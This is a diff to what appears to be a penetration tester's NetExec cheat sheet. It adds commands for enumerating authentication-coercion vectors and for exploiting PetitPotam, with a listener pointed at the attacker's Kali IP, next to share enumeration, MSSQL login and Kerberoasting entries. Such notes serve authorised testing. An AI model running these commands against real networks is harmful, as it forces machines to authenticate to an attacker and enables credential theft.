@@ -29,9 +29,13 @@ nxc smb scope_ips.txt -u $USER -p $PASSWORD --shares
 ```
 nxc mssql $DATABASE -u $USER -p $USERPASS
 ```
-### Checking [[PetitPotam]]
+### Finding all Coersion Vectors
 ```
-nxc smb $IP -M coerce_plus -o METHOD=PetitPotam
+nxc smb $IP -M coerce_plus
+```
+### Exploiting [[PetitPotam]]
+```
+nxc smb $IP -M coerce_plus -o METHOD=PetitPotam LISTENER=$KALIIP
 ```
 ### Kerberoasting
 ```
